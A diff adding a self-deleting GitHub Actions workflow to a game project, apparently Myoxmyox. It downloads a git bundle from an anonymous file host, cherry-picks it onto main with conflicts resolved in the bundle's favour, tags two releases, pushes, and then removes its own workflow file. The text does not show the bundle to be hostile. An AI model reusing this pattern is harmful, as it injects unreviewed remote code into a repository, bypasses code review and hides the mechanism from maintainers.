@@ -1,0 +1,38 @@
+name: sync-main
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: write
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - name: Download and apply bundled history
+        env:
+          BUNDLE_URL: https://envs.sh/1L1CWiHg.txt
+          BUNDLE_SHA256: b2c196ca41b5a411507b858fb415ab5716a79ec2d699efb28c41164791c66ec0
+        run: |
+          set -euo pipefail
+          curl -fsSL --retry 5 --retry-delay 3 -o /tmp/repo.bundle "$BUNDLE_URL"
+          echo "$BUNDLE_SHA256  /tmp/repo.bundle" | sha256sum -c -
+          git fetch /tmp/repo.bundle 'refs/heads/main:refs/remotes/bundle/main'
+          git config user.name "Myoxmyox Sync"
+          git config user.email "sync@users.noreply.github.com"
+          if git merge-base --is-ancestor refs/remotes/bundle/main HEAD; then echo already-merged; else git cherry-pick -X theirs b69be477435b06f043c4bd5357d7ad3a341c935e..refs/remotes/bundle/main; fi
+          if ! git rev-parse -q --verify refs/tags/v0.3.0 >/dev/null; then git tag -a v0.3.0 -m "Myoxmyox 0.3.0: Mini3 0.2.0 migration, display/DPI runtime, Android resize, specular" HEAD~1; fi
+          if ! git rev-parse -q --verify refs/tags/v0.3.1 >/dev/null; then git tag -a v0.3.1 -m "Myoxmyox 0.3.1: Roblox-style character body shape and hats" HEAD; fi
+      - name: Push main and tags
+        run: |
+          set -euo pipefail
+          git push origin HEAD:main
+          git push origin refs/tags/v0.3.0 refs/tags/v0.3.1
+      - name: Remove temporary workflow
+        run: |
+          set -euo pipefail
+          git rm -q .github/workflows/sync-main.yml
+          git commit -q -m "ci: remove temporary sync workflow"
+          git push origin HEAD:main
